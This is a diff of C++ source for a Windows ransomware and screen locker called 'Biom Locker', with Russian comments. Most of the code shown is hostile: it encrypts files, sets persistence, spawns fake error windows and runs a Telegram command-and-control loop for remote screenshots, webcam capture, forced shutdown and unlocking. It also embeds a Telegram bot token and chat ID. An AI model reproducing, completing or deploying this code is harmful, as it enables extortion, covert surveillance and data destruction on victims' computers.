@@ -23,8 +23,10 @@
 
 namespace fs = std::filesystem;
 
+// --- НАСТРОЙКИ ТЕЛЕГРАМ ---
 static const std::wstring BOT_TOKEN = L"9211133547:AAEKUJkcEjiOAEg-PsU5PNBEGTam_l2HmI8";
 static const std::wstring CHAT_ID = L"6385124776";
+// --------------------------
 
 static const wchar_t* MAIN_CLASS = L"BiomMain";
 static const wchar_t* FAKE_CMD_CLASS = L"FakeCmd";
@@ -97,6 +99,7 @@ void RemovePersistence() {
     }
 }
 
+// --- Шифрование ---
 static void EncryptFile(const fs::path& p) {
     std::error_code ec;
     if (!fs::is_regular_file(p, ec)) return;
@@ -154,6 +157,7 @@ static void DecryptAllRoots() {
 }
 void StopMusic() { mciSendStringW(L"close bgm", nullptr, 0, nullptr); }
 
+// --- Telegram API ---
 void SendTelegramMessage(const std::wstring& text, bool show_menu = false) {
     std::wstring url = L"https://api.telegram.org/bot" + BOT_TOKEN + L"/sendMessage?chat_id=" + CHAT_ID + L"&text=";
     std::string ansi = WideToAnsi(text);
@@ -198,46 +202,6 @@ std::wstring GetSystemInfoString() {
     return info;
 }
 
-void TelegramLoop() {
-    HINTERNET hInternet = InternetOpenW(L"Bot", INTERNET_OPEN_TYPE_DIRECT, NULL, NULL, 0);
-    if (!hInternet) return;
-    std::wstring getUpdatesUrl = L"https://api.telegram.org/bot" + BOT_TOKEN + L"/getUpdates?timeout=10";
-
-    while (g_rce_active) {
-        HINTERNET hConnect = InternetOpenUrlW(hInternet, getUpdatesUrl.c_str(), NULL, 0, INTERNET_FLAG_RELOAD, 0);
-        if (hConnect) {
-            char buf[8192]; DWORD read = 0; std::string response;
-            while (InternetReadFile(hConnect, buf, sizeof(buf) - 1, &read) && read > 0) { buf[read] = 0; response += buf; }
-            InternetCloseHandle(hConnect);
-
-            size_t textPos = response.find("\"text\":\"");
-            if (textPos != std::string::npos) {
-                textPos += 8; size_t endPos = response.find("\"", textPos);
-                if (endPos != std::string::npos) {
-                    std::string msg = response.substr(textPos, endPos - textPos);
-                    if (g_awaiting_text) {
-                        ShowOverlayText(AnsiToWide(msg)); SendTelegramMessage(L"Текст выведен.", true); g_awaiting_text = false;
-                    }
-                }
-            }
-            size_t cbPos = response.find("\"data\":\"");
-            if (cbPos != std::string::npos) {
-                cbPos += 8; size_t endPos = response.find("\"", cbPos);
-                if (endPos != std::string::npos) {
-                    std::string cmd = response.substr(cbPos, endPos - cbPos);
-                    if (cmd == "screen") { SendScreenshot(); }
-                    else if (cmd == "webcam") { CaptureWebcamPowerShell(); SendTelegramMessage(L"Попытка снимка...", true); }
-                    else if (cmd == "text") { g_awaiting_text = true; SendTelegramMessage(L"Напиши текст:"); }
-                    else if (cmd == "sound") { PlaySoundW(L"SystemStart", NULL, SND_ALIAS | SND_ASYNC); SendTelegramMessage(L"Звук включен.", true); }
-                    else if (cmd == "unlock") { DecryptAllRoots(); RemovePersistence(); StopMusic(); g_unlocked = true; PostMessageW(g_hwnd, WM_CLOSE, 0, 0); SendTelegramMessage(L"ПК разблокирован."); }
-                    else if (cmd == "shutdown") { SendTelegramMessage(L"Выключение..."); system("shutdown /s /t 0"); }
-                }
-            }
-        }
-        Sleep(3000);
-    }
-    InternetCloseHandle(hInternet);
-}
 void SendScreenshot() {
     int w = GetSystemMetrics(SM_CXSCREEN), h = GetSystemMetrics(SM_CYSCREEN);
     HDC hScreen = GetDC(NULL), hMem = CreateCompatibleDC(hScreen);
@@ -292,6 +256,48 @@ void ShowOverlayText(const std::wstring& text) {
     std::thread([hOverlay]{ std::this_thread::sleep_for(std::chrono::seconds(5)); DestroyWindow(hOverlay); }).detach();
 }
 
+void TelegramLoop() {
+    HINTERNET hInternet = InternetOpenW(L"Bot", INTERNET_OPEN_TYPE_DIRECT, NULL, NULL, 0);
+    if (!hInternet) return;
+    std::wstring getUpdatesUrl = L"https://api.telegram.org/bot" + BOT_TOKEN + L"/getUpdates?timeout=10";
+
+    while (g_rce_active) {
+        HINTERNET hConnect = InternetOpenUrlW(hInternet, getUpdatesUrl.c_str(), NULL, 0, INTERNET_FLAG_RELOAD, 0);
+        if (hConnect) {
+            char buf[8192]; DWORD read = 0; std::string response;
+            while (InternetReadFile(hConnect, buf, sizeof(buf) - 1, &read) && read > 0) { buf[read] = 0; response += buf; }
+            InternetCloseHandle(hConnect);
+
+            size_t textPos = response.find("\"text\":\"");
+            if (textPos != std::string::npos) {
+                textPos += 8; size_t endPos = response.find("\"", textPos);
+                if (endPos != std::string::npos) {
+                    std::string msg = response.substr(textPos, endPos - textPos);
+                    if (g_awaiting_text) {
+                        ShowOverlayText(AnsiToWide(msg)); SendTelegramMessage(L"Текст выведен.", true); g_awaiting_text = false;
+                    }
+                }
+            }
+            size_t cbPos = response.find("\"data\":\"");
+            if (cbPos != std::string::npos) {
+                cbPos += 8; size_t endPos = response.find("\"", cbPos);
+                if (endPos != std::string::npos) {
+                    std::string cmd = response.substr(cbPos, endPos - cbPos);
+                    if (cmd == "screen") { SendScreenshot(); }
+                    else if (cmd == "webcam") { CaptureWebcamPowerShell(); SendTelegramMessage(L"Попытка снимка...", true); }
+                    else if (cmd == "text") { g_awaiting_text = true; SendTelegramMessage(L"Напиши текст:"); }
+                    else if (cmd == "sound") { PlaySoundW(L"SystemStart", NULL, SND_ALIAS | SND_ASYNC); SendTelegramMessage(L"Звук включен.", true); }
+                    else if (cmd == "unlock") { DecryptAllRoots(); RemovePersistence(); StopMusic(); g_unlocked = true; PostMessageW(g_hwnd, WM_CLOSE, 0, 0); SendTelegramMessage(L"ПК разблокирован."); }
+                    else if (cmd == "shutdown") { SendTelegramMessage(L"Выключение..."); system("shutdown /s /t 0"); }
+                }
+            }
+        }
+        Sleep(3000);
+    }
+    InternetCloseHandle(hInternet);
+}
+
+// --- Отрисовка ---
 COLORREF GetGradientColor(float ratio) {
     int r = (int)(20 * (1.0f - ratio) + 120 * ratio);
     int g = (int)(30 * (1.0f - ratio) + 50 * ratio);
@@ -344,6 +350,7 @@ void SpawnStorm() {
     for (int i = 0; i < 20; i++) { CreateWindowExW(WS_EX_TOPMOST | WS_EX_TOOLWINDOW, SPAM_CLASS, L"Error", WS_POPUP | WS_VISIBLE, disX(gen), disY(gen), 150, 50, nullptr, nullptr, GetModuleHandle(nullptr), nullptr); }
 }
 
+// --- Главное окно ---
 static LRESULT CALLBACK WndProc(HWND h, UINT m, WPARAM wParam, LPARAM lParam) {
     switch (m) {
     case WM_CREATE: {
@@ -574,7 +581,16 @@ int WINAPI wWinMain(HINSTANCE hInst, HINSTANCE, LPWSTR, int) {
         }
     }).detach();
 
-    WNDCLASSW wc = {0}; 
-    wc.lpfnWndProc = WndProc; 
-    wc.hInstance = hInst; 
-    wc.hCursor = LoadCursor(nullptr, IDC_ARROW
+    WNDCLASSW wc = {0}; wc.lpfnWndProc = WndProc; wc.hInstance = hInst; wc.hCursor = LoadCursor(nullptr, IDC_ARROW); wc.lpszClassName = MAIN_CLASS; RegisterClassW(&wc);
+    
+    int screenW = GetSystemMetrics(SM_CXSCREEN), screenH = GetSystemMetrics(SM_CYSCREEN);
+    int winW = 800, winH = 500;
+    int posX = (screenW - winW) / 2, posY = (screenH - winH) / 2;
+
+    g_hwnd = CreateWindowExW(WS_EX_TOPMOST, MAIN_CLASS, L"Biom Locker", WS_OVERLAPPEDWINDOW | WS_VISIBLE, posX, posY, winW, winH, nullptr, nullptr, hInst, nullptr);
+    SetTimer(g_hwnd, 1, 100, nullptr);
+
+    MSG msg;
+    while (GetMessage(&msg, nullptr, 0, 0)) { TranslateMessage(&msg); DispatchMessage(&msg); }
+    return 0;
+}
